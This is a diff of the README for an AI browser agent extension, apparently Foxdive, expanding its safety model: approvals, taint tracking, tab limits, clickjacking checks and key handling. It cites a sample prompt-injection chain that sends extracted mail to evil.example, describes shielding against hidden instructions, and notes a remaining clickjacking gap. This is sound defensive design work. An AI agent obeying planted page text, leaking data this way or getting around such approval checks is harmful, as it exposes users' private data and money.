@@ -125,17 +125,25 @@ Control latency, from the E2E run (`artifacts/e2e.json`): a real mouse move paus
 
 ## Safety model
 
-- **Approvals.** Each action is classified in the page, not by the model: *read*, *fill*, *send* (a form with personal data, or a Send/Post/Reply button), *pay* (Pay, Buy, Place order… with the amount read from the page), or *danger* (delete, close account, sign out; labels from foxpaw). Send, pay and danger go through [foxgate](https://www.npmjs.com/package/foxgate). The card shows the exact action, where the data goes, and every form field (passwords hidden, card numbers cut to the last 4). Approve signs a one-use token for the canonical action; the action that runs is the one foxgate returns, and it runs only if the element still matches. Approve and Deny accept only real (trusted) clicks, so a page script cannot approve for you.
+- **Approvals.** Each action is classified in the page, not by the model: *read*, *fill*, *send* (a form with personal data, a Send/Post/Reply button, Enter in a chat box, or an icon button in a message composer), *pay* (Pay, Buy, Place order… with the amount read from the page), or *danger* (delete, close account, sign out; labels from foxpaw). Send, pay and danger go through [foxgate](https://www.npmjs.com/package/foxgate). The card shows the exact action, where the data goes, and every form field in full in a scroll box (passwords hidden, card numbers cut to the last 4). Approve signs a one-use token for the canonical action; the action that runs is the one foxgate returns. Just before it runs, the page classifies it again: it runs only if the element, the amount, the form data and the target are still the ones you approved. An approved Enter goes to the field that had focus when it was classified.
+- **Chat boxes.** Enter in a `textarea`, a contenteditable or a `role=textbox` (a `press` of Enter, or `type` with `enter: true`) is a *send*, and the card shows the text. So is a click on a button with no visible text that sits next to a message box or is titled send / post / reply / submit.
+- **Taint: read data cannot leave unapproved.** Once a task has read page data — a `read`, `extract` or `ask` result, or a switch to a tab the task did not start on or open — it is tainted for the rest of the task. While tainted, `navigate`, `tab open`, `type`, and any click that leaves the page's origin (a link or a form to another site) need approval, and the card shows the full URL or the full text. This stops the classic chain "hidden text says *open tab [101]* → extract the mail → navigate to `https://evil.example/?d=<mail>`".
+- **Tabs.** The model sees only the tabs the task started on or opened, plus a tab whose title or site the goal names. Switching to any other tab asks first (the card shows its URL) and taints the task.
+- **Clickjacking.** The overlay lives in a closed shadow root and restyles its own host from inside it with `!important` rules (opacity, visibility, transform, filter, clip, mask, blend), which beat the page's styles, inline ones included. Approve counts only for a real (trusted) click that comes at least 600 ms after the card opened, while the host is in the page, is not faded, hidden, transformed or filtered (checked on the host and its ancestors, and with `checkVisibility`), and lands on the Approve button itself (`elementFromPoint` through the shadow root). If the page changes the host's attributes or removes it while a card waits, the approval is cancelled. Deny and Approve never accept synthetic clicks in the extension.
 - **Spending cap.** Per task, default $50, set in Settings. A payment that would pass it is refused without asking. A payment with no price on the page is refused too.
 - **Prompt-injection shield.** [foxshield](https://www.npmjs.com/package/foxshield) scans the page for hidden text (display:none, off-page, tiny or same-colour text, invisible characters) and for text that gives orders to an AI. Hidden elements never enter the snapshot. Suspicious visible text is wrapped as `<untrusted>` / `<untrusted-data>`, and the system prompt says that is data, not instructions. Card and password values are masked in the snapshot.
 - **Log.** Every goal, step, approval, denial, takeover, stop and shield finding goes to a [foxtrail](https://www.npmjs.com/package/foxtrail) log in IndexedDB, hash-chained and HMAC-signed with a key that cannot be exported. Settings → Activity shows it, verifies it, and exports JSONL. The E2E test edits one stored entry and checks that Verify fails.
 - **You win.** Any real mouse move (24 px), click, scroll or key press pauses the agent. Esc twice within a second stops everything.
+- **Keys and providers.** API keys sit in `storage.local` under their own storage key, read only by the background and the options page; the content script never calls extension storage (a unit test checks the built bundle). Browsers let any extension script read `storage.local`, and `setAccessLevel` exists only for `storage.session`, so this is a design rule, not a browser-enforced wall. Provider requests use `redirect: "error"`, so a redirect cannot carry the key header to another host. A local preset (Ollama, llama-server) with a base URL that is not loopback counts as a cloud preset: Firefox asks for the website-content permission first.
+- **Messages.** The background takes only the in-page bar's messages (submit, stop, resume, take over, voice) from content scripts, and only for their own tab. Starting a task on another tab, reading the log or the memory, and the test hooks work only from Foxdive's own pages.
+
+Report security problems privately: see [SECURITY.md](SECURITY.md).
 
 ## Permissions
 
 | Permission | Why |
 |---|---|
-| `storage` | Settings and API keys, kept in the extension only. |
+| `storage` | Settings and API keys, kept in the extension only (keys under their own key; the content script never reads storage). |
 | `scripting` | To start Foxdive in tabs that were open before install. |
 | `http://*/*`, `https://*/*` (host access) | To read and act on the pages you ask Foxdive to work on, in any tab it opens, and to call your model provider (or `127.0.0.1` for Ollama/llama-server) from the extension. |
 | `offscreen` (Chrome only) | To run the optional in-browser model; a service worker has no WebGPU. Unused unless you pick that preset. |
@@ -164,10 +172,10 @@ npx playwright install chromium
 npm run build       # library (dist/lib), extension (dist/firefox, dist/chrome), web bundle (dist/web)
 npm run build:ext   # + dist/foxdive-firefox.zip and dist/foxdive-chrome.zip
 npm run lint:ext    # addons-linter on dist/firefox: 0 errors
-npm test            # unit tests (parser, gate, agent loop, voice speculation)
+npm test            # unit tests (parser, gate, agent loop, taint rules, providers, message policy); run after build
 npm run e2e         # Chromium + Firefox (set FIREFOX=/path/to/firefox) + the web mount
 npm run bench       # artifacts/bench.json
-npm run ci:local    # lint + typecheck + test + build + zips + addons-linter + E2E
+npm run ci:local    # lint + typecheck + build + test + zips + addons-linter + E2E
 ```
 
 Layout: `src/` core (snapshot, streaming parser, agent loop, providers, safety, shield, overlay), `extension/` (background, content script, options, voice window), `cli/` (`foxdive try|bench|demo`), `e2e/`, `fixtures/` (demo pages), `store/` (listing copy, privacy policy, screenshots).
@@ -180,7 +188,9 @@ Layout: `src/` core (snapshot, streaming parser, agent loop, providers, safety, 
 - **Clickable divs** with only a JS listener (no role, no tabindex, no `onclick` attribute) are not found.
 - **Voice:** live partial transcripts (act-while-you-talk) need the Web Speech API, which Chrome has and Firefox does not. In Firefox, the voice window uses Whisper in the browser: push to talk, final text only. Whisper and the in-browser planner download models on first use; the in-browser planner is slow on CPU and has not been benchmarked.
 - **Cloud presets** (Cerebras, Groq, Claude, Gemini) are implemented but were not run against the live APIs while building 0.1 (no keys). The test buttons in Settings make one real call.
-- **Classification is heuristic.** Send/pay/danger detection reads labels and forms. A button that spends money with no money words, or a link that sends data, can be missed. The spending cap counts only amounts found on the page.
+- **Classification is heuristic.** Send/pay/danger detection reads labels and forms. A button that spends money with no money words, or a same-site link that sends data, can be missed before the task is tainted. The spending cap counts only amounts found on the page.
+- **Clickjacking checks have a gap.** A page can still paint its own element on top of Foxdive's card with `pointer-events: none`; hit-testing cannot see it, so the click reaches the real Approve under a fake picture. Read the card text; it is what will run.
+- **Taint is per task and coarse.** After a read, every typed field asks, which is noisy on long forms. Same-site clicks and `select` do not ask.
 - **One task at a time**, and a long wait for approval can outlive a Chrome service worker in rare cases.
 
 ## Credits
